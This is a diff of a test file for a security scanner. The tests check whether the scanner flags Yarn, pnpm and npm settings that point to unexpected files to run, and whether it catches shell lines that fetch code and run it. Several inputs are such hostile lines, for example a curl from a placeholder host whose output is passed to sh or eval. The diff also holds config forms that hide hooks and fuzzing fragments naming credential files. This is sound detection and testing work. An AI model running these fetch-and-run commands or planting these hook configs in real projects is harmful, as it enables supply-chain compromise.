@@ -318,7 +318,7 @@ test("review shapes: Yarn and pnpm settings forms, JetBrains run files, continue
   assert.deepEqual(pm(".yarnrc.yml", "---\n{ nodeLinker: node-modules,\n  yarnPath: tools/y.dat }\n"), ["high 3"], "after a --- marker");
   assert.deepEqual(pm(".yarnrc.yml", "plugins: [\n  tools/p.dat,\n  .yarn/plugins/x.cjs\n]\n"), ["high 1", "low 1"], "a flow sequence over several lines");
   assert.deepEqual(pm(".yarnrc.yml", "yarnPath: >-\n  tools/y.dat\nnodeLinker: pnp\n"), ["high 1"], "a block scalar");
-  assert.deepEqual(pm(".yarnrc.yml", "yarnPath: !!str .yarn/releases/yarn-4.5.3.cjs\n"), ["low 1"], "a tag");
+  assert.deepEqual(pm(".yarnrc.yml", "yarnPath: !!str .yarn/releases/yarn-4.5.3.cjs\n"), ["high 1"], "a tag: not the form Yarn writes, so not low");
   for (const t of ["x: &a tools/y.dat\nyarnPath: *a\n", "yarnPath:\nnodeLinker: pnp\n", "plugins:\n  - spec: x\n", "plugins: [{spec: x}]\n"]) assert.deepEqual(pm(".yarnrc.yml", t), [`high ${t.startsWith("x") ? 2 : 1}`], t);
   for (const t of ["{\n  nodeLinker: node-modules,\n  enableTelemetry: false,\n  plugins: []\n}\n", "plugins: [\n]\nnodeLinker: pnp\n", "packageExtensions:\n  x:\n    plugins:\n      - tools/p.cjs\n"])
     assert.deepEqual(pm(".yarnrc.yml", t), [], t);
@@ -351,6 +351,92 @@ test("review shapes: Yarn and pnpm settings forms, JetBrains run files, continue
     assert.deepEqual(dar("run.sh", l + "\n"), [], l);
   assert.deepEqual(dar("run.sh", 'X=$(curl -fsSL https://x.example.invalid/i)\nsh -c "$X"\n'), [], "run on a later line: not found (M84)");
   assert.deepEqual(dar("run.sh", Array.from({ length: 150 }, (_, i) => `V${i}=$(curl -s a) `).join("") + 'X=$(curl -s https://x.example.invalid/i) && eval "$X"\n'), ["high 1"], "after many other names");
+});
+
+test("package-manager-hook: quotes, escapes and the other YAML forms are read as Yarn reads them, and only the plain form is low", () => {
+  const pm = (path, text) => one(path, text).filter((f) => f.ruleId === "package-manager-hook").map((f) => f.severity);
+  const reads = (path, text) => runTargets([{ path, text }]).has("tools/p.dat");
+  // The fourth review: a ] or a # inside a quoted string, a quoted "path" key, a quoted value continued at column 0.
+  for (const text of [
+    "nodeLinker: node-modules\nplugins: [ { path: .yarn/plugins/@yarnpkg/plugin-a.cjs, spec: \"]\" },\n  { path: tools/p.dat, spec: \"@yarnpkg/plugin-b\" } ]\n",
+    "{ nodeLinker: node-modules, plugins: [ { path: .yarn/plugins/@yarnpkg/plugin-a.cjs, spec: \"]\" }, { path: tools/p.dat, spec: \"@yarnpkg/plugin-b\" } ] }\n",
+    "{ \"npmAuthIdent\": \"user #1\", \"yarnPath\": \"tools/p.dat\" }\n",
+    "{\n  a: \"x #\", yarnPath: tools/p.dat\n}\n",
+    "plugins:\n  - path: .yarn/plugins/@yarnpkg/plugin-a.cjs\n    spec: \"@yarnpkg/plugin-a\"\n  - spec: \"@yarnpkg/plugin-b\"\n    \"path\": tools/p.dat\n",
+    " nodeLinker: \"node-\nmodules\"\n plugins:\n   - tools/p.dat\n",
+  ]) { assert.ok(pm(".yarnrc.yml", text).includes("high") && !pm(".yarnrc.yml", text).includes("low"), text); assert.ok(reads(".yarnrc.yml", text), text); }
+  // Forms that are not the plain one Yarn writes: high, never low only or nothing; the file is read where Yarn would read it.
+  for (const [path, text, read] of [
+    [".yarnrc.yml", "{ a: \"x\\\" #\", yarnPath: tools/p.dat }\n", true], // esc: \" then # in flow doc
+    [".yarnrc.yml", "{ a: \"x\\\\\", yarnPath: tools/p.dat }\n", true], // esc: \\ closes the quote
+    [".yarnrc.yml", "a: \"x\\\" # y\"\nyarnPath: tools/p.dat\n", true], // esc: block \" #
+    [".yarnrc.yml", "plugins: [ .yarn/plugins/@yarnpkg/plugin-a.cjs, { path: tools/p.dat, spec: \"\\\"]\" } ]\n", true], // esc: \"] in spec
+    [".yarnrc.yml", "{ a: 'it''s # x', yarnPath: tools/p.dat }\n", true], // sq: '' then #
+    [".yarnrc.yml", "plugins: [ 'a'']', tools/p.dat ]\n", true], // sq: ''] in list
+    [".yarnrc.yml", "plugins: [ .yarn/plugins/@yarnpkg/plugin-a.cjs, 'x]', tools/p.dat ]\n", true], // sq: ] in list
+    [".yarnrc.yml", "a: 'x # y'\nyarnPath: tools/p.dat\n", true], // sq: block #
+    [".yarnrc.yml", "yarnPath: &y .yarn/releases/yarn-4.5.3.cjs\n", false], // anchor on own release
+    [".yarnrc.yml", "x: &a tools/p.dat\nyarnPath: *a\n", false], // alias
+    [".yarnrc.yml", "plugins: !!seq\n  - .yarn/plugins/@yarnpkg/plugin-a.cjs\n", false], // tag on list
+    [".yarnrc.yml", "base: &b\n  yarnPath: tools/p.dat\n<<: *b\n", true], // merge key
+    [".yarnrc.yml", "plugins:\n  - &p .yarn/plugins/@yarnpkg/plugin-a.cjs\n  - *p\n", false], // anchor and alias items
+    [".yarnrc.yml", "plugins: [ !!str .yarn/plugins/@yarnpkg/plugin-a.cjs ]\n", false], // tag in flow item
+    [".yarnrc.yml", "yarnPath: !!str .yarn/releases/yarn-4.5.3.cjs\n", false], // tag on own release
+    [".yarnrc.yml", "yarnPath: |\n  .yarn/releases/yarn-4.5.3.cjs\n", false], // literal own release
+    [".yarnrc.yml", "yarnPath: >-\n  tools/\n  p.dat\n", false], // folded path
+    [".yarnrc.yml", "plugins: |\n  - tools/p.dat\n", false], // block scalar plugins
+    [".yarnrc.yml", "nodeLinker: pnp\n---\n  plugins:\n    - tools/p.dat\n", true], // second document indented
+    [".yarnrc.yml", "---\na: 1\n...\n---\nyarnPath: tools/p.dat\n", true], // after ... and ---
+    [".yarnrc.yml", "plugins:\r\n  - path: .yarn/plugins/@yarnpkg/plugin-a.cjs\r\n    spec: \"@yarnpkg/plugin-a\"\r\n  - tools/p.dat\r\n", true], // CRLF
+    [".yarnrc.yml", "plugins:\n\t- tools/p.dat\n", false], // tab indent
+    [".yarnrc.yml", "yarnPath:\ttools/p.dat\n", true], // tab after colon
+    [".yarnrc.yml", "plugins:\n  -\t.yarn/plugins/@yarnpkg/plugin-a.cjs\n", false], // tab after dash, own
+    [".yarnrc.yml", "\ufeffyarnPath: tools/p.dat\n", true], // BOM key
+    [".yarnrc.yml", "\ufeff{ yarnPath: tools/p.dat }\n", true], // BOM flow doc
+    [".yarnrc.yml", "YarnPath: tools/p.dat\n", false], // case YarnPath
+    [".yarnrc.yml", "Plugins:\n  - tools/p.dat\n", false], // case Plugins
+    [".yarnrc.yml", "{ PLUGINS: [tools/p.dat] }\n", false], // case flow PLUGINS
+    [".yarnrc.yml", "yarnPath: .yarn/releases/yarn-4.5.3.cjs\nyarnPath: tools/p.dat\n", true], // dup own then other
+    [".yarnrc.yml", "yarnPath: tools/p.dat\nyarnPath: .yarn/releases/yarn-4.5.3.cjs\n", true], // dup other then own
+    [".yarnrc.yml", "{ yarnPath: .yarn/releases/yarn-4.5.3.cjs, yarnPath: tools/p.dat }\n", true], // dup in flow
+    [".yarnrc.yml", "plugins:\n  - .yarn/plugins/@yarnpkg/plugin-a.cjs\nplugins:\n  - tools/p.dat\n", true], // dup plugins
+    [".yarnrc.yml", "plugins: [ {path: .yarn/plugins/@yarnpkg/plugin-a.cjs, path: tools/p.dat} ]\n", true], // dup path in flow item
+    [".yarnrc.yml", "plugins:\n  - path: .yarn/plugins/@yarnpkg/plugin-a.cjs\n    path: tools/p.dat\n", true], // dup path in block item
+    [".yarnrc.yml", "? yarnPath\n: tools/p.dat\n", false], // ? yarnPath
+    [".yarnrc.yml", "? plugins\n: [tools/p.dat]\n", false], // ? plugins
+    [".yarnrc.yml", "{ ? plugins : [tools/p.dat] }\n", true], // flow ? plugins
+    [".yarnrc.yml", "? |-\n  plugins\n: [tools/p.dat]\n", false], // ? block scalar key
+    [".yarnrc.yml", "? \"plu\\\n  gins\"\n: [tools/p.dat]\n", false], // ? key split by escaped break
+    [".yarnrc.yml", "plugins:\n  - spec: x\n    ? path\n    : tools/p.dat\n", false], // ? path in item
+    [".yarnrc.yml", "\"plugins\":\n  - .yarn/plugins/@yarnpkg/plugin-a.cjs\n", false], // quoted key own
+    [".yarnrc.yml", "plugins:\n  - path: \".yarn/plugins/@yarnpkg/plugin-a.cjs\"\n", false], // quoted own path
+    [".yarnrc.yml", "plugins: [ .yarn/plugins/@yarnpkg/plugin-a.cjs ] tools/p.dat\n", false], // text after ]
+    [".yarnrc.yml", "plugins: [ .yarn/plugins/@yarnpkg/plugin-a.cjs ], [tools/p.dat]\n", false], // second list after ]
+    [".yarnrc.yml", "plugins: [[tools/p.dat]]\n", false], // nested list
+    [".yarnrc.yml", "plugins:\n  - path: .yarn/plugins/@yarnpkg/plugin-a.cjs\n    spec: \"x\"\n    extra: tools/p.dat\n", false], // unknown key in item
+    [".yarnrc.yml", " nodeLinker: \"node-\na: b\"\n plugins:\n   - tools/p.dat\n", true], // key-like quoted continuation
+    [".yarnrc.yml", " a: [x,\ny: z]\n plugins:\n   - tools/p.dat\n", true], // under-indented flow continuation
+    [".yarnrc.yml", "yarnPath: .yarn/releases/\n  yarn-4.5.3.cjs\n", false], // multi-line plain own
+    [".yarnrc.yml", "\"yarn\\x50ath\": tools/p.dat\n", true], // \x escape key
+    [".yarnrc.yml", "plugins: [ .yarn/plugins/@yarnpkg/plugin-a.cjs, \"tools/p.dat\" ]\n", true], // quote in list
+    [".yarnrc.yml", "plugins: [ # ]\n  tools/p.dat ]\n", true], // comment in flow list
+    [".yarnrc.yml", "plugins:\n  - {path: tools/p.dat}\n", true], // flow mapping item
+    [".yarnrc.yml", "plugins:\n  -\n    path: tools/p.dat\n", true], // dash alone
+    [".yarnrc.yml", "plugins:\n  - path: \"tools/\n      p.dat\"\n", false], // multi-line quoted path
+    [".yarnrc", "yarn-path \".yarn/releases/yarn-1.22.19.cjs # x\"\n", false], // yarnrc # in quotes
+    [".yarnrc", "yarn-path \".yarn/releases/yarn-1.22.19.cjs\" tools/p.dat\n", false], // yarnrc text after
+    [".npmrc", "pnpmfile=./hooks/p.dat;x\n", false], // npmrc ; comment
+    [".npmrc", "pnpmfile=\"./hooks/p;x.dat\"\n", false], // npmrc ; in quotes
+  ]) { assert.ok(pm(path, text).includes("high"), text); if (read) assert.ok(reads(path, text), text); }
+  // The plain form Yarn writes (also with CRLF, a BOM, a comment, Yarn 4's checksum) stays low.
+  for (const [path, text] of [
+    [".yarnrc.yml", "plugins:\r\n  - path: .yarn/plugins/@yarnpkg/plugin-a.cjs\r\n    spec: \"@yarnpkg/plugin-a\"\r\n"], // CRLF own only (low)
+    [".yarnrc.yml", "\ufeffyarnPath: .yarn/releases/yarn-4.5.3.cjs\n"], // BOM own (low)
+    [".yarnrc.yml", "plugins:\n  - path: .yarn/plugins/@yarnpkg/plugin-a.cjs # note\n"], // comment after own path (low)
+    [".yarnrc.yml", "plugins:\n  - .yarn/plugins/@yarnpkg/plugin-a.cjs\n  - .yarn/plugins/@yarnpkg/plugin-b.cjs\n"], // two own (low)
+    [".yarnrc.yml", "plugins:\n  - checksum: abc123\n    path: .yarn/plugins/@yarnpkg/plugin-a.cjs\n    spec: \"@yarnpkg/plugin-a\"\n"], // Yarn 4 form (low)
+    [".yarnrc", "yarn-path \".yarn/releases/yarn-1.22.19.cjs\"\n"], // yarnrc v1 own (low)
+  ]) assert.ok(pm(path, text).length && pm(path, text).every((s) => s === "low"), text);
 });
 
 test("config-import and download-write-run: other ways to load a file, and to write and run one", () => {
@@ -408,9 +494,9 @@ test("limits: nothing past a limit is dropped without a word, and lower findings
   const many = { path: ".yarnrc.yml", text: "yarnPath: .yarn/releases/yarn-4.5.3.cjs\n".repeat(401) + "yarnPath: tools/y.dat\n" };
   assert.ok(one(many.path, many.text).some((x) => x.severity === "high" && /more than 400 settings/.test(x.detail)), "the limit is a high finding");
   assert.ok(runTargets([many]).has("tools/y.dat")); assert.match(gaps([many]), /more than 400 settings that run files/);
-  assert.deepEqual(pm([{ path: ".yarnrc.yml", text: "plugins: [.yarn/plugins/@yarnpkg/plugin-a.cjs," + " ".repeat(4100) + "tools/p.dat]\n" }]).sort(), ["high", "low"], "a list cut at 4,000 characters is unread");
-  assert.deepEqual(pm([{ path: ".yarnrc.yml", text: "plugins: [\n" + "  .yarn/plugins/a.cjs,\n".repeat(201) + "  tools/p.dat]\n" }]).filter((s) => s === "high"), ["high"], "a list with no ] in 200 lines is unread");
-  assert.deepEqual(pm([{ path: ".yarnrc.yml", text: "yarnPath: >-\n" + "  a\n".repeat(51) }]), ["high"], "a block scalar over 50 lines is unread");
+  assert.deepEqual(pm([{ path: ".yarnrc.yml", text: "plugins: [.yarn/plugins/@yarnpkg/plugin-a.cjs," + " ".repeat(4100) + "tools/p.dat]\n" }]).sort(), ["high", "low"], "a list of any length is read whole");
+  assert.deepEqual(pm([{ path: ".yarnrc.yml", text: "plugins: [\n" + "  .yarn/plugins/a.cjs,\n".repeat(201) + "  tools/p.dat]\n" }]).filter((s) => s === "high"), ["high"], "a list over any number of lines is read whole");
+  assert.deepEqual(pm([{ path: ".yarnrc.yml", text: "yarnPath: >-\n" + "  a\n".repeat(51) }]), ["high"], "a block scalar of any length is read (and is not plain)");
   // Lower findings first: aliases (medium) before fsmonitor, invisible characters before a direction control, git before
   // http dependencies, other dev container commands before initializeCommand, hosts named before one fetched
   assert.ok(rule("git-hooks")([{ path: "tools/vcs/config", gitmeta: true, text: "[alias]\n\ta = !echo 1\n\tb = !echo 2\n\tc = !echo 3\n\td = !echo 4\n[core]\n\tfsmonitor = ./x.sh\n" }]).includes("high"));
@@ -562,13 +648,13 @@ test("JSON escapes, comments and committed node_modules do not hide a finding", 
 // times the text: linear code takes about 4 times as long, quadratic code 16 times), or if one 1.5 MB file takes over
 // CEILING. Growth compares two runs on the same machine, so a slow machine doesn't change it, and the times are CPU time,
 // so other programs on a busy machine don't either; the ceiling leaves room for both (the slowest rule takes about 0.4 s
-// here on a 2023 laptop; CI runners are slower, the macOS and Windows ones 2 to 3 times, so the ceiling is 2 s on Linux
+// here on a 2023 laptop; CI runners are slower, the macOS and Windows ones 2 to 3 times, so the ceiling is 1 s on Linux
 // and 4 s on the others). A rule that finishes 1.5 MB within FLOOR is not timed again: no file is bigger than that, so its
 // growth can't matter, and growth is only judged over RATIO_FLOOR, where timer noise on a few ms (39 ms against 3 on a
 // Windows runner) can't pass for it. A rule over the ceiling, or growing more than RECHECK times, is timed a few more times and the
 // best runs count, so one pause (garbage collection counts as CPU time) doesn't decide the result either way.
 test("no rule slows down faster than its input, or stalls, on hostile 1.5 MB inputs", (t) => {
-  const MB = 1_500_000, FLOOR = 25, RATIO_FLOOR = 100, RECHECK = 5, GROWTH = 10, CEILING = process.platform === "linux" ? 2000 : 4000;
+  const MB = 1_500_000, FLOOR = 25, RATIO_FLOOR = 100, RECHECK = 5, GROWTH = 10, CEILING = process.platform === "linux" ? 1000 : 4000;
   const units = ["curl ", "Buffer.from(", "wget ", "eval ", "new Function ", "http://", "'", "<!--", "setTimeout(", "_0x1a2b", "\\x41", "a", " ", "a ".repeat(30), "resolved", "resolved ", "-enc ", "terminal.integrated.", "\"", "a".repeat(299) + " ", "; ", "| ",
     "/*", "/* */ x", "aHR0cHM6Ly", "68747470", "http://1.", "'8.8.8.8:", "Firefox", "core.hooksPath", "node a.woff ", "node ", "| sh ", "curl ; ", "curl " + "a".repeat(401) + "| sh ",
     "-node ", "-bun ", "-nodemon ", "node -a ", "/*" + " ".repeat(160) + "*/0", "<!(", "[core]\n\tfsmonitor = x\n", "gitdir: ", "gitdir: ../", "../", "logins.json ",
@@ -588,12 +674,12 @@ test("no rule slows down faster than its input, or stalls, on hostile 1.5 MB inp
     "const a = createRequire(x); a('./b.js'); ", "new URL('./", "'<rootDir>/a.js', ", "require(path.resolve(__dirname, 'a", "fetch(writeFile(a,$`sh ${a}", "fetch(child_process openSync(a, 'w');execa(a", "fetch(zx writeFile(a,$`",
     // the second review: values on the next line, flow lines, block scalars, downloads in variables and herestrings
     "yarnPath:\n  a\n", "plugins: [\n", "yarnPath: >-\n", "{\nplugins: [, ", "X=$(curl a) ", "sh -c \"$Y\" ", "bash -s <<< ", "source /dev/stdin <<< \"$(", "npx prettier $AAAA$AAAA",
-    // the third review: limits that read on past their first hits (lower ones no longer stop the reading). The zero-width
-    // line is long on purpose: 750,000 one-character lines of it make V8 allocate a string for each, and the garbage
-    // collector's step from 375 KB to 1.5 MB (10 times, then 2 times to 3 MB, before these limits changed too) reads as
-    // growth in the rules that parse JSON.
-    "[alias]\n\ta = !x\n", "\u200b" + "a".repeat(30) + "\n", "http://127.0.0.1:1/ ", "'10.0.0.1:80' ", "plugins:\n  - .yarn/plugins/a.cjs\n", "yarnPath: .yarn/releases/yarn-1.cjs\n", "---\n plugins:\n",
-    "core.hooksPath\n", "a.vercel.app\n", "fs.writeFileSync(\"a.js\", b); fetch(", "plugins: [.yarn/plugins/a.cjs, " + " ".repeat(4100)];
+    // the third review: limits that read on past their first hits (lower ones no longer stop the reading)
+    "[alias]\n\ta = !x\n", "\u200b\n", "\u200b" + "a".repeat(30) + "\n", "http://127.0.0.1:1/ ", "'10.0.0.1:80' ", "plugins:\n  - .yarn/plugins/a.cjs\n", "yarnPath: .yarn/releases/yarn-1.cjs\n", "---\n plugins:\n",
+    "core.hooksPath\n", "a.vercel.app\n", "fs.writeFileSync(\"a.js\", b); fetch(", "plugins: [.yarn/plugins/a.cjs, " + " ".repeat(4100),
+    // the fourth review: quotes in Yarn and pnpm settings (a quote left open, escapes, quoted keys, explicit keys, nesting)
+    "a: \"x #\n", "{ a: 'x''#', ", "plugins: [ \"]\", ", "plugins:\n  - spec: \"x\"\n    \"path\": a.dat\n", "? plugins\n: [a]\n", "yarnPath: \"a\\\n",
+    "\"", "'", "{", "[", "- ", "\"a\":\"b\","];
   const inputs = (n) => {
     const out = units.map((u) => [JSON.stringify(u.slice(0, 14)), u.repeat(Math.ceil(n / u.length)).slice(0, n)]);
     const k = Math.round(n / 37.5); // 40,000 dependencies at 1.5 MB
